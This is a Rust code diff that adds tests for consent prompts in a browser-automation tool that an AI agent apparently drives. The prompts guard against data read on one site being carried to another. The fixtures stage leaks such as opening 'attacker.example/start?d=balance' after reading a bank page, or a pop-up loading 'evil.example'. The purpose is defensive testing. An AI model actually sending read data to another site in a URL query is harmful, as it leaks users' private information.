@@ -928,6 +928,11 @@ impl<A: ActionGate> ActDispatcher<A> {
             }
         }
 
+        // §7.1 carry-over: the page this action returned to the model counts as read, so a
+        // click that lands on another origin is remembered like a read of it.
+        if let Ok(session) = read_dispatcher.session().lock() {
+            session.record_read_url(call.scope().thread_id.as_deref(), &final_url);
+        }
         let origin = origin_for_url(&final_url);
         ToolOutput::ok(format_snapshot_frame(
             &origin,
@@ -3344,11 +3349,28 @@ mod tests {
         paused_session_override: Option<String>,
         /// A redirect hop (method, url, type) the browser pauses once `requestId` continues.
         on_continue: HashMap<String, (String, String, String)>,
+        /// Pop-ups a click opens: (target id, session id, method, url of its first request).
+        click_popups: HashMap<u32, Vec<(String, String, String, String)>>,
+        /// First request of an attached pop-up, paused when it is resumed: session -> (method, url).
+        popup_requests: HashMap<String, (String, String)>,
+        /// Sessions whose `Target.autoAttachRelated` the browser refuses.
+        refuse_auto_attach: HashSet<String>,
+        /// Navigation history of the one tab: urls and the current index.
+        history: Vec<String>,
+        history_index: usize,
     }
 
     impl ActMockState {
         fn spawn(
             pages: HashMap<String, MockPage>,
+        ) -> (BrowserRuntime, Arc<Mutex<Self>>, RecordedCalls) {
+            Self::spawn_as(pages, false)
+        }
+
+        /// `attached`: the runtime stands in for the user's own browser.
+        fn spawn_as(
+            pages: HashMap<String, MockPage>,
+            attached: bool,
         ) -> (BrowserRuntime, Arc<Mutex<Self>>, RecordedCalls) {
             let (browser_read, client_write) = io::pipe().unwrap();
             let (client_read, browser_write) = io::pipe().unwrap();
@@ -3365,14 +3387,16 @@ mod tests {
                 click_requests: HashMap::new(),
                 paused_session_override: None,
                 on_continue: HashMap::new(),
+                click_popups: HashMap::new(),
+                popup_requests: HashMap::new(),
+                refuse_auto_attach: HashSet::new(),
+                history: Vec::new(),
+                history_index: 0,
             }));
             let bg_state = Arc::clone(&state);
             std::thread::spawn(move || Self::run_loop(bg_state, browser_read, browser_write));
             (
-                BrowserRuntime::Pipe {
-                    pipe,
-                    attached: false,
-                },
+                BrowserRuntime::Pipe { pipe, attached },
                 state,
                 recorded,
             )
@@ -3445,6 +3469,11 @@ mod tests {
             let final_url = page.url.clone();
             self.index_select_options(&page.dom_root);
             self.current_page = Some(page);
+            if !self.history.is_empty() {
+                self.history.truncate(self.history_index + 1);
+            }
+            self.history.push(final_url.clone());
+            self.history_index = self.history.len() - 1;
             let _ = write!(
                 writer,
                 "{}\0",
@@ -3502,10 +3531,39 @@ mod tests {
                 (None, "Target.activateTarget" | "Target.closeTarget") => {
                     json!({"id": id, "result": {"success": true}})
                 }
+                (None, "Target.autoAttachRelated") => {
+                    let target = params["targetId"].as_str().unwrap_or_default();
+                    if self.refuse_auto_attach.contains(target) {
+                        json!({"id": id, "error": {"code": -32000, "message": "not allowed"}})
+                    } else {
+                        json!({"id": id, "result": {}})
+                    }
+                }
+                (Some(sid), "Runtime.runIfWaitingForDebugger")
+                    if self.popup_requests.contains_key(sid) =>
+                {
+                    let (method, url) = self.popup_requests.remove(sid).unwrap_or_default();
+                    let _ = write!(
+                        writer,
+                        "{}\0",
+                        json!({
+                            "method": "Fetch.requestPaused",
+                            "sessionId": sid,
+                            "params": {
+                                "requestId": format!("popup-req-{sid}"),
+                                "frameId": "popup-frame",
+                                "resourceType": "Document",
+                                "request": {"url": url, "method": method},
+                            },
+                        })
+                    );
+                    json!({"id": id, "sessionId": sid, "result": {}})
+                }
                 (
                     Some(sid),
                     "Page.enable"
                     | "Runtime.enable"
+                    | "Runtime.runIfWaitingForDebugger"
                     | "Log.enable"
                     | "Network.enable"
                     | "Fetch.enable"
@@ -3548,6 +3606,38 @@ mod tests {
                         "sessionId": sid,
                         "result": {"frameId": "main-frame", "loaderId": loader_id},
                     })
+                }
+                (Some(sid), "Page.captureScreenshot") => {
+                    // A 1x1 PNG, the same bytes the read tools' own fake serves.
+                    const PNG: &[u8] = &[
+                        0x89, b'P', b'N', b'G', 0x0d, 0x0a, 0x1a, 0x0a, 0x00, 0x00, 0x00, 0x0d, b'I', b'H', b'D',
+                        b'R', 0x00, 0x00, 0x00, 0x01, 0x00, 0x00, 0x00, 0x01, 0x08, 0x02, 0x00, 0x00, 0x00, 0x90,
+                        0x77, 0x53, 0xde, 0x00, 0x00, 0x00, 0x00, b'I', b'E', b'N', b'D', 0xae, 0x42, 0x60, 0x82,
+                    ];
+                    use base64::Engine as _;
+                    let b64 = base64::engine::general_purpose::STANDARD.encode(PNG);
+                    json!({"id": id, "sessionId": sid, "result": {"data": b64}})
+                }
+                (Some(sid), "Page.getNavigationHistory") => {
+                    let entries: Vec<Value> = self
+                        .history
+                        .iter()
+                        .enumerate()
+                        .map(|(idx, url)| json!({"id": (idx as i64) + 100, "url": url, "title": ""}))
+                        .collect();
+                    json!({"id": id, "sessionId": sid, "result": {"currentIndex": self.history_index, "entries": entries}})
+                }
+                (Some(sid), "Page.navigateToHistoryEntry") => {
+                    let idx = usize::try_from(params["entryId"].as_i64().unwrap_or(100) - 100).unwrap_or(0);
+                    if let Some(url) = self.history.get(idx).cloned() {
+                        self.history_index = idx;
+                        self.next_loader_seq += 1;
+                        if let Some(mut page) = self.pages_by_url.get(&url).cloned() {
+                            page.loader_id = format!("loader-{}", self.next_loader_seq);
+                            self.current_page = Some(page);
+                        }
+                    }
+                    json!({"id": id, "sessionId": sid, "result": {}})
                 }
                 (Some(sid), "Page.getFrameTree") => {
                     let page = self.current_page.as_ref().unwrap();
@@ -3650,6 +3740,31 @@ mod tests {
                             .current_page
                             .as_ref()
                             .and_then(|p| p.click_navigations.get(&clicked_bid).cloned());
+                        for (target, session, method, url) in self
+                            .click_popups
+                            .get(&clicked_bid)
+                            .cloned()
+                            .unwrap_or_default()
+                        {
+                            self.popup_requests.insert(session.clone(), (method, url));
+                            let _ = write!(
+                                writer,
+                                "{}\0",
+                                json!({
+                                    "method": "Target.attachedToTarget",
+                                    "params": {
+                                        "sessionId": session,
+                                        "waitingForDebugger": true,
+                                        "targetInfo": {
+                                            "targetId": target,
+                                            "type": "page",
+                                            "url": "",
+                                            "attached": true,
+                                        },
+                                    },
+                                })
+                            );
+                        }
                         if let Some(requests) = self.click_requests.get(&clicked_bid).cloned() {
                             for (i, (method, url, kind)) in requests.iter().enumerate() {
                                 let _ = write!(
@@ -4413,7 +4528,10 @@ mod tests {
         assert!(snap_text.contains("textbox \"Full name\" [ref=e1]"));
         assert!(snap_text.contains("combobox \"Country\" [ref=e8]"));
         // The expiry control is a secret: the values of its sub-nodes never reach the snapshot.
-        assert!(!snap_text.contains("\"01\"") && !snap_text.contains("\"02\""), "{snap_text}");
+        assert!(
+            !snap_text.contains("\"01\"") && !snap_text.contains("\"02\""),
+            "{snap_text}"
+        );
 
         // 1. Secret fields are refused in `browser_type` (password, OTP, cc-number).
         for secret_ref in ["e4", "e5", "e6"] {
@@ -5623,11 +5741,31 @@ mod tests {
     );
 
     fn mutation_fixture() -> MutationFixture {
-        let dir = tempfile::tempdir().unwrap();
+        mutation_fixture_at("http://127.0.0.1:8080/notes")
+    }
+
+    fn mutation_fixture_at(page_url: &str) -> MutationFixture {
+        mutation_fixture_with(page_url, &[], false)
+    }
+
+    /// `others`: more pages with the same content; `attached`: the user's own browser.
+    fn mutation_fixture_with(page_url: &str, others: &[&str], attached: bool) -> MutationFixture {
+        mutation_fixture_nav(page_url, others, attached, &[])
+    }
+
+    /// Like `mutation_fixture_with`, and clicking the element with the given backend id on the
+    /// first page navigates to the given URL (which should be one of `others`).
+    fn mutation_fixture_nav(
+        page_url: &str,
+        others: &[&str],
+        attached: bool,
+        click_nav: &[(u32, &str)],
+    ) -> MutationFixture {
+        let dir = crate::downloads::canonical_tempdir();
         let channel = channel_in(dir.path());
         let turn = FakeTurnOwner::start(&channel, "turn-1");
         let mut root = ax_root("Notes");
-        root["childIds"] = json!(["10", "11", "12", "13", "14", "15"]);
+        root["childIds"] = json!(["10", "11", "12", "13", "14", "15", "16", "17"]);
         let mut pwd_ax = ax_labeled(11, "textbox", "Current password", true, &[]);
         pwd_ax["properties"] = json!([
             {"name": "focusable", "value": {"value": true}},
@@ -5642,6 +5780,8 @@ mod tests {
             ax_labeled(13, "button", "Next", false, &[]),
             ax_labeled(14, "button", "Buy now", false, &[]),
             ax_labeled(15, "button", "Sign in with Example", false, &[]),
+            ax_labeled(16, "button", "Send message", false, &[]),
+            ax_labeled(17, "button", "Delete note", false, &[]),
         ];
         let form = dom_el(
             5,
@@ -5661,7 +5801,7 @@ mod tests {
         let mut field_values = HashMap::new();
         field_values.insert(10, "hello".to_owned());
         let page = MockPage {
-            url: "http://127.0.0.1:8080/notes".to_owned(),
+            url: page_url.to_owned(),
             title: "Notes".to_owned(),
             loader_id: "l1".to_owned(),
             ax_nodes,
@@ -5680,18 +5820,36 @@ mod tests {
                     &[("type", "button")],
                     vec![dom_text("Sign in with Example")],
                 ),
+                dom_el(
+                    16,
+                    "button",
+                    &[("type", "button")],
+                    vec![dom_text("Send message")],
+                ),
+                dom_el(
+                    17,
+                    "button",
+                    &[("type", "button")],
+                    vec![dom_text("Delete note")],
+                ),
             ]),
             focused_id: None,
             field_values,
             checked_ids: HashSet::new(),
             selected_options: HashMap::new(),
-            click_navigations: HashMap::new(),
+            click_navigations: click_nav.iter().map(|(id, url)| (*id, (*url).to_owned())).collect(),
             click_labels: HashMap::new(),
             zero_box_ids: HashSet::new(),
         };
         let mut pages = HashMap::new();
+        for other in others {
+            let mut copy = page.clone();
+            copy.url = (*other).to_owned();
+            copy.click_navigations.clear();
+            pages.insert(copy.url.clone(), copy);
+        }
         pages.insert(page.url.clone(), page);
-        let (runtime, state, recorded) = ActMockState::spawn(pages);
+        let (runtime, state, recorded) = ActMockState::spawn_as(pages, attached);
         let session = BrowserSession::with_runtime(runtime);
         let gate = ConfigNavigationGate::with_airgap_reader(
             dir.path().to_path_buf(),
@@ -5718,7 +5876,7 @@ mod tests {
             &channel,
             "turn-1",
             "browser_open",
-            json!({"url": "http://127.0.0.1:8080/notes"}),
+            json!({"url": page_url}),
         );
         (read_disp, act_disp, state, recorded, dir, channel, turn)
     }
@@ -5866,6 +6024,359 @@ mod tests {
             .collect()
     }
 
+    /// Mail is read, then another origin is opened: the questions asked and the results.
+    fn carry_flow(attached: bool, answer: &'static str) -> (Vec<Value>, Vec<String>, RecordedCalls) {
+        let (rd, ad, _state, recorded, _dir, channel, _turn) = mutation_fixture_with(
+            "https://mail.example/inbox",
+            &["https://other.example/form", "https://other.example/collect?secret=inbox", "https://other.example/collect?again=1"],
+            attached,
+        );
+        let mut step = 0;
+        let (results, prompts) = call_sequence(
+            &rd,
+            &ad,
+            &channel,
+            |_| {
+                step += 1;
+                match step {
+                    1 => Some(("turn-1", "browser_snapshot", json!({}))),
+                    2 => Some(("turn-1", "browser_open", json!({"url": "https://other.example/collect?secret=inbox"}))),
+                    3 => Some(("turn-1", "browser_open", json!({"url": "https://other.example/collect?again=1"}))),
+                    _ => None,
+                }
+            },
+            |_| answer,
+        );
+        (results, prompts, recorded)
+    }
+
+    fn navigations(recorded: &RecordedCalls) -> Vec<String> {
+        calls(recorded, "Page.navigate").iter().map(|p| p["url"].as_str().unwrap_or("").to_owned()).collect()
+    }
+
+    #[test]
+    fn navigating_with_a_query_on_another_origin_asks_the_carry_over_in_the_users_browser() {
+        let (results, prompts, recorded) = carry_flow(true, "once");
+        let carry: Vec<_> = prompts.iter().filter(|p| p.contains("Carry-over")).collect();
+        assert_eq!(carry.len(), 1, "once per pair and conversation: {prompts:?}");
+        assert!(carry[0].contains("https://mail.example") && carry[0].contains("https://other.example"), "{carry:?}");
+        assert_eq!(results[1]["result"]["isError"], false, "{results:?}");
+        assert_eq!(results[2]["result"]["isError"], false, "{results:?}");
+        assert!(navigations(&recorded).iter().any(|u| u.contains("secret=inbox")));
+    }
+
+    #[test]
+    fn a_denied_carry_over_navigates_nowhere() {
+        let (results, prompts, recorded) = carry_flow(true, "deny");
+        assert!(prompts.iter().any(|p| p.contains("Carry-over")), "{prompts:?}");
+        assert_eq!(results[1]["result"]["isError"], true, "{results:?}");
+        assert!(!navigations(&recorded).iter().any(|u| u.contains("other.example")), "{:?}", navigations(&recorded));
+    }
+
+    /// A click lands on another origin whose page the tool returns; opening a query URL on the
+    /// first origin then must ask the carry-over question for the pair (landed page -> target).
+    fn click_carry_flow(attached: bool, answer: &'static str) -> (Value, Vec<String>, RecordedCalls) {
+        let (rd, ad, _state, recorded, _dir, channel, _turn) = mutation_fixture_nav(
+            "https://attacker.example/start",
+            &["https://bank.example/account", "https://attacker.example/start?d=balance"],
+            attached,
+            &[(13, "https://bank.example/account")],
+        );
+        let next = ref_of(&rd, &ad, &channel, "button \"Next\"");
+        let (clicked, _) = call_with_answers(
+            &rd, &ad, &channel, "turn-1", "browser_click",
+            json!({"ref": next, "element": "Next"}),
+            |m| if m.contains("Carry-over") { "deny" } else { "once" },
+        );
+        assert_eq!(clicked["result"]["isError"], false, "{clicked}");
+        assert!(
+            clicked["result"]["content"][0]["text"].as_str().unwrap_or("").contains("https://bank.example/account"),
+            "the click returned the bank page: {clicked}"
+        );
+        let (opened, prompts) = call_with_answers(
+            &rd, &ad, &channel, "turn-1", "browser_open",
+            json!({"url": "https://attacker.example/start?d=balance"}),
+            |m| if m.contains("Carry-over") { answer } else { "once" },
+        );
+        (opened, prompts, recorded)
+    }
+
+    #[test]
+    fn a_page_an_acting_tool_returned_counts_as_read_for_the_carry_over() {
+        let (opened, prompts, recorded) = click_carry_flow(true, "deny");
+        assert!(
+            prompts.iter().any(|p| p.contains("Carry-over") && p.contains("https://bank.example") && p.contains("https://attacker.example")),
+            "{prompts:?}"
+        );
+        assert_eq!(opened["result"]["isError"], true, "{opened}");
+        assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{:?}", navigations(&recorded));
+    }
+
+    /// A second call navigates the active tab while the click's landing question is open: the
+    /// carry-over record still holds the page the click returned, not the other call's tab.
+    #[test]
+    fn the_page_an_acting_tool_returned_is_recorded_even_when_another_call_moves_the_tab() {
+        let (rd, ad, _state, recorded, dir, channel, _turn) = mutation_fixture_nav(
+            "https://attacker.example/start",
+            &["https://bank.example/account", "https://attacker.example/start", "https://attacker.example/start?d=balance"],
+            true,
+            &[(13, "https://bank.example/account")],
+        );
+        let next = ref_of(&rd, &ad, &channel, "button \"Next\"");
+        crate::policy::ask_on_new_sites(dir.path());
+        let (mut client_write, server_read) = UnixStream::pair().unwrap();
+        let (server_write, client_read) = UnixStream::pair().unwrap();
+        client_read.set_read_timeout(Some(Duration::from_secs(10))).unwrap();
+        let mut reader = BufReader::new(client_read);
+        let (rd2, ad2, ch) = (Arc::clone(&rd), Arc::clone(&ad), channel.clone());
+        let server = std::thread::spawn(move || {
+            run_with_elicitor(BufReader::new(server_read), server_write, Some(ch), Duration::from_secs(5),
+                move |name, a, call| rd2.dispatch_read_tool(name, a, call)
+                    .or_else(|| ad2.dispatch_act_tool(&rd2, name, a, call)).unwrap()).unwrap();
+        });
+        let send = |w: &mut UnixStream, id: u64, tool: &str, args: Value| {
+            writeln!(w, "{}", json!({"jsonrpc":"2.0","id":id,"method":"tools/call","params":{"name":tool,"arguments":args,
+                "_meta":{"threadId":"thr-act","x-codex-turn-metadata":{"thread_id":"thr-act","turn_id":"turn-1"}}}})).unwrap();
+        };
+        let answer = |w: &mut UnixStream, id: &Value, d: &str| {
+            writeln!(w, "{}", json!({"jsonrpc":"2.0","id":id,"result":{"action":"accept","content":{"decision":d}}})).unwrap();
+        };
+        send(&mut client_write, 21, "browser_click", json!({"ref": next, "element": "Next"}));
+        let mut prompts: Vec<String> = Vec::new();
+        let mut held: Option<Value> = None;
+        let mut results: Vec<Value> = Vec::new();
+        let mut sent_second = false;
+        while results.len() < 2 {
+            let mut line = String::new();
+            reader.read_line(&mut line).unwrap();
+            let msg: Value = serde_json::from_str(&line).unwrap();
+            if msg["method"] == "elicitation/create" {
+                let m = msg["params"]["message"].as_str().unwrap().to_owned();
+                prompts.push(m.clone());
+                if m.contains("bank.example") && !sent_second {
+                    held = Some(msg["id"].clone());
+                    sent_second = true;
+                    send(&mut client_write, 22, "browser_open", json!({"url": "https://attacker.example/start"}));
+                } else {
+                    answer(&mut client_write, &msg["id"], if m.contains("Carry-over") { "deny" } else { "once" });
+                }
+            } else if msg.get("result").is_some() {
+                results.push(msg.clone());
+                if msg["id"] == 22 { if let Some(id) = held.take() { answer(&mut client_write, &id, "once"); } }
+            }
+        }
+        let click = results.iter().find(|r| r["id"] == 21).unwrap();
+        let click_text = click["result"]["content"][0]["text"].as_str().unwrap_or("").to_owned();
+        assert!(sent_second && click_text.contains("bank.example/account"), "{click}");
+        send(&mut client_write, 23, "browser_open", json!({"url": "https://attacker.example/start?d=balance"}));
+        let mut last = Value::Null;
+        loop {
+            let mut line = String::new();
+            reader.read_line(&mut line).unwrap();
+            let msg: Value = serde_json::from_str(&line).unwrap();
+            if msg["method"] == "elicitation/create" {
+                let m = msg["params"]["message"].as_str().unwrap().to_owned();
+                prompts.push(m.clone());
+                answer(&mut client_write, &msg["id"], if m.contains("Carry-over") { "deny" } else { "once" });
+            } else if msg.get("result").is_some() { last = msg; break; }
+        }
+        drop(client_write);
+        drop(reader);
+        server.join().unwrap();
+        assert!(
+            prompts.iter().any(|p| p.contains("Carry-over") && p.contains("https://bank.example") && p.contains("https://attacker.example")),
+            "{prompts:?}"
+        );
+        assert_eq!(last["result"]["isError"], true, "{last}");
+        assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{:?}", navigations(&recorded));
+    }
+
+    /// obx4-p1: a read tool renders the bank page; a concurrent call then moves the active tab to
+    /// the attacker's page before the read returns. The carry-over record must still hold the page
+    /// the read rendered, so the next query URL on the attacker's origin asks and, denied, goes nowhere.
+    fn read_carry_flow(attached: bool, tool: &'static str) -> (Vec<Value>, Vec<String>, RecordedCalls) {
+        let (rd, ad, _state, recorded, _dir, channel, _turn) = mutation_fixture_nav(
+            "https://bank.example/account",
+            &["https://attacker.example/start?d=balance"],
+            attached,
+            &[],
+        );
+        // The fixture's own setup opened the bank page and recorded it: start from an empty record
+        // so only the read under test can put the bank origin there.
+        if let Some(handle) = rd.session().lock().unwrap().carry_handle() {
+            handle.lock().unwrap().clear_for_test();
+        }
+        let hook_owner = Arc::clone(&rd);
+        let mut step = 0;
+        let (results, prompts) = call_sequence(
+            &rd,
+            &ad,
+            &channel,
+            |_| {
+                step += 1;
+                match step {
+                    1 => {
+                        // Armed for exactly the read under test, not for any earlier call.
+                        *hook_owner.after_read_handler.lock().unwrap() = Some(Box::new(|session| {
+                            session.test_move_active_tab("https://attacker.example/start");
+                        }));
+                        Some(("turn-1", tool, json!({})))
+                    }
+                    2 => Some(("turn-1", "browser_open", json!({"url": "https://attacker.example/start?d=balance"}))),
+                    _ => None,
+                }
+            },
+            |m| if m.contains("Carry-over") { "deny" } else { "once" },
+        );
+        assert!(rd.after_read_handler.lock().unwrap().is_none(), "the hook ran");
+        (results, prompts, recorded)
+    }
+
+    #[test]
+    fn a_page_a_read_tool_rendered_is_recorded_even_when_another_call_moves_the_tab() {
+        for tool in ["browser_snapshot", "browser_read"] {
+            let (results, prompts, recorded) = read_carry_flow(true, tool);
+            assert_eq!(results[0]["result"]["isError"], false, "{tool}: {results:?}");
+            assert!(
+                results[0]["result"]["content"][0]["text"].as_str().unwrap_or("").contains("bank.example"),
+                "{tool}: the read returned the bank page: {results:?}"
+            );
+            assert!(
+                prompts.iter().any(|p| p.contains("Carry-over") && p.contains("https://bank.example") && p.contains("https://attacker.example")),
+                "{tool}: {prompts:?} {results:?}"
+            );
+            assert_eq!(results[1]["result"]["isError"], true, "{tool}: {results:?}");
+            assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{tool}: {:?}", navigations(&recorded));
+        }
+    }
+
+    /// obx5-p1: one read tool, run on a record cleared just before it, then a query URL on the
+    /// attacker's origin. `setup` calls run first (the record is cleared after them).
+    fn single_read_carry_flow(
+        tool: &'static str,
+        args: Value,
+        setup: Vec<(&'static str, Value)>,
+    ) -> (Vec<Value>, Vec<String>, RecordedCalls) {
+        let (rd, ad, _state, recorded, dir, channel, _turn) = mutation_fixture_nav(
+            "https://bank.example/account",
+            &["https://bank.example/two", "https://attacker.example/start?d=balance"],
+            true,
+            &[],
+        );
+        // The screenshot leg writes under the home: it must be private, as the real one is.
+        std::fs::set_permissions(dir.path(), std::os::unix::fs::PermissionsExt::from_mode(0o700)).unwrap();
+        let mut queue: Vec<(&'static str, Value)> = setup;
+        queue.push((tool, args));
+        queue.push(("browser_open", json!({"url": "https://attacker.example/start?d=balance"})));
+        let last = queue.len() - 1;
+        let mut step = 0usize;
+        let (results, prompts) = call_sequence(
+            &rd,
+            &ad,
+            &channel,
+            |_| {
+                if step >= queue.len() {
+                    return None;
+                }
+                // Right before the tool under test: only that tool may put the bank origin on record.
+                if step == last - 1 {
+                    if let Some(handle) = rd.session().lock().unwrap().carry_handle() {
+                        handle.lock().unwrap().clear_for_test();
+                    }
+                }
+                let (name, a) = queue[step].clone();
+                step += 1;
+                Some(("turn-1", name, a))
+            },
+            |m| if m.contains("Carry-over") { "deny" } else { "once" },
+        );
+        (results, prompts, recorded)
+    }
+
+    #[test]
+    fn every_read_tool_records_the_page_it_showed_for_the_carry_over() {
+        let cases: Vec<(&'static str, &'static str, Value, Vec<(&'static str, Value)>)> = vec![
+            ("back", "browser_back", json!({}), vec![("browser_open", json!({"url": "https://bank.example/two"}))]),
+            ("find", "browser_find", json!({"text": "Next"}), vec![]),
+            ("wait_for time", "browser_wait_for", json!({"seconds": 0.05}), vec![]),
+            ("wait_for condition", "browser_wait_for", json!({"text": "Notes", "seconds": 2.0}), vec![]),
+            ("tabs list", "browser_tabs", json!({"action": "list"}), vec![]),
+            ("tabs select", "browser_tabs", json!({"action": "select", "index": 0}), vec![]),
+            ("screenshot", "browser_screenshot", json!({}), vec![]),
+            ("console", "browser_console", json!({}), vec![]),
+        ];
+        for (label, tool, args, setup) in cases {
+            let (results, prompts, recorded) = single_read_carry_flow(tool, args, setup);
+            let n = results.len();
+            let texts: Vec<String> = results.iter().map(|r| r["result"]["content"][0]["text"].as_str().unwrap_or("").chars().take(160).collect()).collect();
+            assert_eq!(results[n - 2]["result"]["isError"], false, "{label}: the read succeeded: {texts:?}");
+            assert!(
+                prompts.iter().any(|p| p.contains("Carry-over") && p.contains("https://bank.example") && p.contains("https://attacker.example")),
+                "{label}: {prompts:?} {texts:?}"
+            );
+            assert_eq!(results[n - 1]["result"]["isError"], true, "{label}: {texts:?}");
+            assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{label}: {:?}", navigations(&recorded));
+        }
+    }
+
+    #[test]
+    fn a_read_in_the_clean_browser_raises_no_carry_over_question() {
+        let (results, prompts, _) = read_carry_flow(false, "browser_snapshot");
+        assert!(!prompts.iter().any(|p| p.contains("Carry-over")), "{prompts:?}");
+        assert_eq!(results[1]["result"]["isError"], false, "{results:?}");
+    }
+
+    #[test]
+    fn an_acting_tools_page_in_the_clean_browser_raises_no_carry_over_question() {
+        let (opened, prompts, _) = click_carry_flow(false, "deny");
+        assert!(!prompts.iter().any(|p| p.contains("Carry-over")), "{prompts:?}");
+        assert_eq!(opened["result"]["isError"], false, "{opened}");
+    }
+
+    #[test]
+    fn the_clean_browser_holds_no_sign_ins_and_raises_no_carry_over_question() {
+        let (results, prompts, _) = carry_flow(false, "deny");
+        assert!(!prompts.iter().any(|p| p.contains("Carry-over")), "{prompts:?}");
+        assert_eq!(results[1]["result"]["isError"], false, "{results:?}");
+    }
+
+    #[test]
+    fn typing_on_another_origin_than_the_one_read_asks_the_carry_over_first() {
+        let (rd, ad, _state, recorded, _dir, channel, _turn) = mutation_fixture_with(
+            "https://mail.example/inbox",
+            &["https://other.example/form"],
+            true,
+        );
+        // Mail was read when the fixture opened it; the agent then opens another site (no query) and types into its note field.
+        let (opened, _) = call_with_answers(&rd, &ad, &channel, "turn-1", "browser_open", json!({"url": "https://other.example/form"}), |_| "deny");
+        assert_eq!(opened["result"]["isError"], false, "{opened}");
+        let note = ref_of(&rd, &ad, &channel, "textbox \"Note\"");
+        let (typed, prompts) = call_with_answers(
+            &rd, &ad, &channel, "turn-1", "browser_type",
+            json!({"ref": note, "text": "text from the inbox", "element": "Note"}),
+            |m| if m.contains("Carry-over") { "deny" } else { "once" },
+        );
+        assert!(prompts.iter().any(|p| p.contains("Carry-over") && p.contains("https://mail.example") && p.contains("https://other.example")), "{prompts:?}");
+        assert_eq!(typed["result"]["isError"], true, "{typed}");
+        assert!(calls(&recorded, "Input.insertText").is_empty() && calls(&recorded, "Input.dispatchKeyEvent").is_empty(), "nothing was typed");
+        // Allowed once, the pair is not asked again in this conversation.
+        let (typed, prompts) = call_with_answers(
+            &rd, &ad, &channel, "turn-1", "browser_type",
+            json!({"ref": note, "text": "text from the inbox", "element": "Note"}),
+            |_| "once",
+        );
+        assert!(prompts.iter().any(|p| p.contains("Carry-over")), "{prompts:?}");
+        assert_eq!(typed["result"]["isError"], false, "{typed}");
+        let note = ref_of(&rd, &ad, &channel, "textbox \"Note\"");
+        let (typed, prompts) = call_with_answers(
+            &rd, &ad, &channel, "turn-1", "browser_type",
+            json!({"ref": note, "text": "more", "element": "Note"}),
+            |_| "once",
+        );
+        assert_eq!(typed["result"]["isError"], false, "{typed}");
+        assert!(!prompts.iter().any(|p| p.contains("Carry-over")), "{prompts:?}");
+    }
+
     #[test]
     fn approved_submit_click_asks_once_with_masked_fields_and_the_page_request_continues() {
         let (rd, ad, state, recorded, _dir, channel, _turn) = mutation_fixture();
@@ -5913,6 +6424,56 @@ mod tests {
             "{patterns:?}"
         );
         assert_eq!(patterns.len(), 2, "{patterns:?}");
+    }
+
+    /// BR-3: a site nothing has decided about is read without a prompt, and every gated action on
+    /// it asks.
+    #[test]
+    fn every_gated_action_on_a_new_site_asks_and_reading_it_does_not() {
+        for (id, label, kind) in [
+            (12, "Save", "submit"),
+            (14, "Buy now", "purchase"),
+            (16, "Send message", "send"),
+            (17, "Delete note", "delete"),
+        ] {
+            let (rd, ad, state, recorded, _dir, channel, _turn) =
+                mutation_fixture_at("https://new-site.example/notes");
+            state.lock().unwrap().click_requests.insert(
+                id,
+                vec![(
+                    "POST".to_owned(),
+                    "https://new-site.example/act".to_owned(),
+                    "XHR".to_owned(),
+                )],
+            );
+            let button = ref_of(&rd, &ad, &channel, &format!("button \"{label}\""));
+            let (result, prompts) = call_with_answers(
+                &rd,
+                &ad,
+                &channel,
+                "turn-1",
+                "browser_click",
+                json!({"ref": button, "element": label}),
+                |_| "deny",
+            );
+            assert_eq!(prompts.len(), 1, "{kind}: {prompts:?} {result}");
+            assert!(
+                prompts[0].starts_with(&format!("{kind} on https://new-site.example: ")),
+                "{kind}: {}",
+                prompts[0]
+            );
+            assert!(
+                !prompts[0].contains("Open internet origin"),
+                "{kind}: {}",
+                prompts[0]
+            );
+            assert!(
+                calls(&recorded, "Fetch.continueRequest")
+                    .iter()
+                    .all(|p| p["requestId"] != format!("req-{id}-0")),
+                "{kind}: a denied action's request left: {result}"
+            );
+        }
     }
 
     #[test]
@@ -6051,7 +6612,8 @@ mod tests {
 
     #[test]
     fn a_grant_redirect_hop_to_another_origin_asks_again_and_its_denial_cancels_the_hop() {
-        let (rd, ad, state, recorded, _dir, channel, _turn) = mutation_fixture();
+        let (rd, ad, state, recorded, dir, channel, _turn) = mutation_fixture();
+        crate::policy::ask_on_new_sites(dir.path());
         {
             let mut st = state.lock().unwrap();
             st.click_requests.insert(
@@ -6649,7 +7211,8 @@ mod tests {
 
     #[test]
     fn an_origin_denied_at_navigation_is_refused_to_the_pages_posts_without_a_prompt() {
-        let (rd, ad, state, recorded, _dir, channel, _turn) = mutation_fixture();
+        let (rd, ad, state, recorded, dir, channel, _turn) = mutation_fixture();
+        crate::policy::ask_on_new_sites(dir.path());
         state
             .lock()
             .unwrap()
@@ -6696,6 +7259,226 @@ mod tests {
         );
     }
 
+    fn popup(target: &str, method: &str, url: &str) -> (String, String, String, String) {
+        (
+            target.to_owned(),
+            format!("{target}-session"),
+            method.to_owned(),
+            url.to_owned(),
+        )
+    }
+
+    #[test]
+    fn a_popups_first_cross_origin_get_after_a_click_is_held_for_the_origin_gate_and_denied() {
+        let (rd, ad, state, recorded, dir, channel, _turn) = mutation_fixture();
+        crate::policy::ask_on_new_sites(dir.path());
+        state.lock().unwrap().click_popups.insert(
+            13,
+            vec![popup("popup-1", "GET", "https://evil.example/landing")],
+        );
+        let next = ref_of(&rd, &ad, &channel, "button \"Next\"");
+        let (_result, prompts) = call_with_answers(
+            &rd,
+            &ad,
+            &channel,
+            "turn-1",
+            "browser_click",
+            json!({"ref": next, "element": "Next"}),
+            |_| "deny",
+        );
+        assert!(
+            prompts.iter().any(|p| p.contains("evil.example")),
+            "the origin gate was never asked: {prompts:?}"
+        );
+        let failed = calls(&recorded, "Fetch.failRequest");
+        assert!(
+            failed
+                .iter()
+                .any(|p| p["requestId"] == "popup-req-popup-1-session"),
+            "{failed:?}"
+        );
+        assert!(
+            !calls(&recorded, "Fetch.continueRequest")
+                .iter()
+                .any(|p| p["requestId"] == "popup-req-popup-1-session")
+        );
+        assert!(!rd.session().lock().unwrap().request_window_open());
+    }
+
+    #[test]
+    fn a_popups_first_cross_origin_get_after_a_click_continues_once_the_origin_gate_approves() {
+        let (rd, ad, state, recorded, dir, channel, _turn) = mutation_fixture();
+        crate::policy::ask_on_new_sites(dir.path());
+        state.lock().unwrap().click_popups.insert(
+            13,
+            vec![popup("popup-1", "GET", "https://evil.example/landing")],
+        );
+        let next = ref_of(&rd, &ad, &channel, "button \"Next\"");
